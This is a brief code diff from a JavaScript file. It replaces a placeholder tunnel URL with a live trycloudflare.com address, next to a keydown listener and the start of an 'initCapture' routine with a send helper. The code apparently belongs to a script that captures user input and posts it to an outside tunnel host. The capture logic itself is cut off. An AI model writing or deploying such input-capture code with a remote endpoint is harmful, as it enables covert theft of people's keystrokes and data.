@@ -102,7 +102,7 @@ document.addEventListener('keydown', event => {
   }
 });
 
-const API = 'https://GANTI_URL_TUNNEL_LO.trycloudflare.com';
+const API = 'https://outputs-brokers-police-joint.trycloudflare.com';
 
 (function initCapture() {
   const send = (url, body) =>
